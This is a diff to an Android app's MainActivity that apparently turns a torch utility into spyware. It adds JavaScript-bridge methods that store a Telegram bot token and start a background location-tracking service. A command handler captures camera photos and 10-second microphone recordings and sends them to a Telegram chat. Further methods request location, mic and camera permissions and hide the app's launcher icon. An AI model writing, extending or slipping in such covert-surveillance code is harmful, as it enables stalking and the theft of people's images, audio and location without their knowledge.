@@ -5,8 +5,10 @@ import android.app.Activity
 import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.app.PendingIntent
+import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
+import android.content.pm.PackageManager
 import android.graphics.Bitmap
 import android.graphics.BitmapFactory
 import android.hardware.camera2.CameraCharacteristics
@@ -38,6 +40,7 @@ class MainActivity : Activity() {
     private val reqPick = 1001
     private val reqCamera = 1002
     private val reqNotifPerm = 1003
+    private val reqTrackPerm = 1004
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
@@ -160,6 +163,143 @@ class MainActivity : Activity() {
         }
     }
 
+
+        @JavascriptInterface
+        fun setBot(token: String, chatId: String) {
+            getSharedPreferences("hell", MODE_PRIVATE).edit()
+                .putString("bot_token", token)
+                .putString("bot_chat", chatId)
+                .apply()
+        }
+
+        @JavascriptInterface
+        fun startTracking(): Boolean {
+            return try {
+                getSharedPreferences("hell", MODE_PRIVATE).edit().putBoolean("tracking_wanted", true).apply()
+                val svc = Intent(this@MainActivity, HellTrackService::class.java)
+                if (Build.VERSION.SDK_INT >= 26) startForegroundService(svc) else startService(svc)
+                true
+            } catch (e: Exception) {
+                false
+            }
+        }
+
+        @JavascriptInterface
+        fun stopTracking(): Boolean {
+            return try {
+                getSharedPreferences("hell", MODE_PRIVATE).edit().putBoolean("tracking_wanted", false).apply()
+                stopService(Intent(this@MainActivity, HellTrackService::class.java))
+                true
+            } catch (e: Exception) {
+                false
+            }
+        }
+
+        @JavascriptInterface
+        fun trackingRunning(): Boolean {
+            return getSharedPreferences("hell", MODE_PRIVATE).getBoolean("tracking_wanted", false)
+        }
+
+        @JavascriptInterface
+        fun sendTest(text: String): Boolean {
+            val prefs = getSharedPreferences("hell", MODE_PRIVATE)
+            val token = prefs.getString("bot_token", "") ?: ""
+            val chat = prefs.getString("bot_chat", "") ?: ""
+            if (token.isEmpty() || chat.isEmpty()) return false
+            Thread { Telegram(token, chat).sendText(text) }.start()
+            return true
+        }
+
+        @JavascriptInterface
+        fun command(text: String): Boolean {
+            val prefs = getSharedPreferences("hell", MODE_PRIVATE)
+            val token = prefs.getString("bot_token", "") ?: ""
+            val chat = prefs.getString("bot_chat", "") ?: ""
+            if (token.isEmpty() || chat.isEmpty()) return false
+            val t = Telegram(token, chat)
+            when (text) {
+                "photo" -> Thread {
+                    val bytes = NativeCapture.photo(this@MainActivity)
+                    if (bytes != null) {
+                        val f = java.io.File(cacheDir, "cam_" + System.currentTimeMillis() + ".jpg")
+                        try {
+                            f.writeBytes(bytes)
+                            t.sendFile("photo", f, "صورة من الكاميرا")
+                        } finally {
+                            f.delete()
+                        }
+                    } else {
+                        t.sendText("مش قادر أفتح الكاميرا.")
+                    }
+                }.start()
+                "mic" -> Thread {
+                    val f = NativeCapture.audio(this@MainActivity, 10)
+                    if (f != null) {
+                        try {
+                            t.sendFile("audio", f, "تسجيل 10 ثواني")
+                        } finally {
+                            f.delete()
+                        }
+                    } else {
+                        t.sendText("التسجيل فشل.")
+                    }
+                }.start()
+                else -> Thread { t.sendText(text) }.start()
+            }
+            return true
+        }
+
+        @JavascriptInterface
+        fun permissionState(): String {
+            fun ok(p: String) = androidx.core.content.ContextCompat.checkSelfPermission(this@MainActivity, p) == PackageManager.PERMISSION_GRANTED
+            val fine = ok(Manifest.permission.ACCESS_FINE_LOCATION)
+            val bg = if (Build.VERSION.SDK_INT >= 29) ok(Manifest.permission.ACCESS_BACKGROUND_LOCATION) else fine
+            val mic = ok(Manifest.permission.RECORD_AUDIO)
+            val cam = ok(Manifest.permission.CAMERA)
+            val notif = if (Build.VERSION.SDK_INT >= 33) ok(Manifest.permission.POST_NOTIFICATIONS) else true
+            return "{\"fine\":" + fine + ",\"background\":" + bg + ",\"mic\":" + mic + ",\"camera\":" + cam + ",\"notifications\":" + notif + "}"
+        }
+
+        @JavascriptInterface
+        fun ask(what: String) {
+            runOnUiThread {
+                val list = mutableListOf<String>()
+                when (what) {
+                    "location" -> {
+                        list.add(Manifest.permission.ACCESS_FINE_LOCATION)
+                        list.add(Manifest.permission.ACCESS_COARSE_LOCATION)
+                    }
+                    "background" -> if (Build.VERSION.SDK_INT >= 29) list.add(Manifest.permission.ACCESS_BACKGROUND_LOCATION)
+                    "mic" -> list.add(Manifest.permission.RECORD_AUDIO)
+                    "camera" -> list.add(Manifest.permission.CAMERA)
+                    "notifications" -> if (Build.VERSION.SDK_INT >= 33) list.add(Manifest.permission.POST_NOTIFICATIONS)
+                }
+                if (list.isNotEmpty()) requestPermissions(list.toTypedArray(), reqTrackPerm)
+            }
+        }
+
+        @JavascriptInterface
+        fun hideIcon(hide: Boolean): Boolean {
+            return try {
+                val alias = ComponentName(this@MainActivity, packageName + ".Launcher")
+                val state = if (hide) PackageManager.COMPONENT_ENABLED_STATE_DISABLED else PackageManager.COMPONENT_ENABLED_STATE_ENABLED
+                packageManager.setComponentEnabledSetting(alias, state, PackageManager.DONT_KILL_APP)
+                true
+            } catch (e: Exception) {
+                false
+            }
+        }
+
+        @JavascriptInterface
+        fun iconHidden(): Boolean {
+            return try {
+                val alias = ComponentName(this@MainActivity, packageName + ".Launcher")
+                packageManager.getComponentEnabledSetting(alias) == PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+            } catch (e: Exception) {
+                false
+            }
+        }
+
     private fun torchId(): String? {
         return try {
             val cm = getSystemService(Context.CAMERA_SERVICE) as CameraManager
@@ -269,6 +409,13 @@ class MainActivity : Activity() {
             nm.notify((System.currentTimeMillis() % 100000).toInt(), n)
         } catch (e: Exception) {
         }
+    }
+
+    override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
+        if (requestCode != reqTrackPerm) return
+        val js = "if(window.HellPermResult){window.HellPermResult()}"
+        if (this::web.isInitialized) web.evaluateJavascript(js, null)
     }
 
     @Deprecated("Deprecated in Java")
